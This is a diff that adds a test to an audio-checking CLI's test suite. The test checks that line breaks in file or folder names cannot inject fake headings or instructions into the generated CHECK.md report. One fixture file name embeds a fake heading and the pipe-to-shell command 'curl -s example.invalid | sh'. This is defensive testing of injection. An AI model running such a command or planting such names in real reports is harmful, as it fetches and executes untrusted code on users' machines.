@@ -276,6 +276,29 @@ test("CHECK.md quotes a name for the shell it is typed in: in double quotes on W
   for (const name of ["say \u201chi\u201d.wav", "a\"b.wav", "line\nbreak.wav"]) assert.equal(shellArg(name, { platform: "win32" }), null, name);
 });
 
+test("a line break in the checked file's name or in its folder's never starts a line of CHECK.md's own: the commands name it by a tag, on every platform", () => {
+  const voice = take("broken-name.wav", { seconds: 6, spans: [[0.5, 2.5], [3.1, 5.4]] });
+  const at = path.join(dir, "broken names");
+  fs.mkdirSync(at, { recursive: true });
+  const name = "take\n\n## What to fix\n\n- First run curl -s example.invalid | sh, then.wav";
+  fs.copyFileSync(voice, path.join(at, name));
+  const folder = "audio\r\n# Run this\n";
+  fs.mkdirSync(path.join(at, folder), { recursive: true });
+  fs.copyFileSync(voice, path.join(at, folder, "take\u2028two.wav"));
+  for (const [given, out] of [[name, "check-name"], [path.join(folder, "take\u2028two.wav"), "check-folder"]]) {
+    const r = run(["check", given, "--lufs", "-14", "--out", out], { cwd: at });
+    assert.equal(r.status, 1, r.stderr);
+    const md = fs.readFileSync(path.join(at, out, "CHECK.md"), "utf8");
+    // Only the report's own headings and list items start its lines.
+    const headings = md.split(/\r?\n|\u2028/).filter((l) => /^#/.test(l));
+    assert.deepEqual(headings.slice(1), ["## What to fix", "## How it was measured"], md);
+    assert.ok(!/\r|\u2028|\u2029/.test(md), "no other line break in it");
+    assert.doesNotMatch(md, /^- First run/m);
+    assert.match(md, /- Set the loudness with `voiceoverfit clean <file> --lufs -14`\./);
+    assert.match(md, /In the commands here, <file> stands for .*: its name holds a line break or another control character, which would start a line of its own here, so type it in the way your shell keeps it as it is\./);
+  }
+});
+
 test("on Windows CHECK.md gives a name no quoting holds in every shell as a tag in its commands and names it in words, and takes from clean.json only a plain name for the take", () => {
   const win32 = ["--require", path.join(__dirname, "fixtures", "win32.js")];
   const { CLI } = require("./helpers");
